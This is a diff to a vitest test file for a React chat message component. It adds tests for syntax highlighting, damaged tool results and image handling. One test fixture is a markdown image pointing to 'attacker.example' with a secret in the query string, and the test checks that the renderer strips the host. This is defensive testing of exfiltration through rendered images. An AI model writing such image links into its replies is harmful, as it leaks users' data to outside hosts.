@@ -2,6 +2,7 @@ import { renderToStaticMarkup } from "react-dom/server";
 import { describe, expect, it } from "vitest";
 
 import { Message } from "@/components/message";
+import { loadHighlighting } from "@/hooks/use-highlighting";
 import type { ChatMessage, ChatPart, ToolPart } from "@/lib/chat-message";
 
 function render(message: Partial<ChatMessage>, active = false) {
@@ -40,7 +41,8 @@ describe("Message", () => {
     expect(render({ parts: [text("**hi**")] })).toMatch(/<strong[^>]*>hi</);
   });
 
-  it("highlights code blocks and gives them a copy button", () => {
+  it("highlights code blocks and gives them a copy button", async () => {
+    await loadHighlighting();
     const markup = render({ parts: [text("```js\nconst a = 1;\n```")] });
 
     expect(markup).toContain('<span class="hljs-keyword">const</span>');
@@ -55,6 +57,26 @@ describe("Message", () => {
     expect(markup).not.toContain("<script");
     expect(markup).not.toContain("javascript:");
   });
+
+  it("shows an image's text without loading it", () => {
+    const markup = render({
+      parts: [text("![a chart](https://attacker.example/?d=secret)")],
+    });
+
+    expect(markup).toContain("a chart");
+    expect(markup).not.toContain("attacker.example");
+  });
+
+  it.each([null, "441", {}])(
+    "survives the damaged tool result %j",
+    (output) => {
+      const markup = render({
+        parts: [call({ state: "output-available", output })],
+      });
+
+      expect(markup).toContain("Failed");
+    },
+  );
 
   it("says when a reply was cut short", () => {
     const message = { parts: [text("Hel")] };
